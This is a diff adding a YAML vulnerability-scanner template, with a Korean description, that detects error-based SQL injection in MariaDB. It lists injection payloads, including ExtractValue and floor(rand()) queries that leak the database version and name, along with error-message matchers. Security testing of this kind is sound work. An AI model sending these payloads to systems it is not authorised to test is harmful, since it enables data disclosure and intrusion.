@@ -1,0 +1,35 @@
+id: sqli-mariadb-error
+
+info:
+  name: 'MariaDB Error-Based SQL Injection'
+  severity: 'critical'
+  description: |
+    MariaDB 특화 에러 메시지 노출 탐지.
+    MySQL과 유사하나 MariaDB 고유 함수·에러 패턴 포함.
+
+definition:
+  method: ['GET', 'POST']
+  position: ['query', 'body', 'form_field', 'cookie']
+
+payloads:
+  - "'"
+  - "' AND 1=1--"
+  - "' AND 1=2--"
+  - "1 AND ExtractValue(1,concat(0x7e,@@version_compile_os))--"
+  - "1 AND (SELECT 1 FROM (SELECT COUNT(*),concat(database(),floor(rand(0)*2))x FROM information_schema.tables GROUP BY x)a)--"
+
+matchers-condition: or
+
+matchers:
+  - type: word
+    words:
+      - 'mariadb'
+      - 'you have an error in your sql syntax'
+      - 'warning: mysql'
+      - 'xpath syntax error'
+      - 'duplicate entry'
+
+  - type: regex
+    regex:
+      - '\d+\.\d+\.\d+-MariaDB'
+      - 'MariaDB.*[Ee]rror'
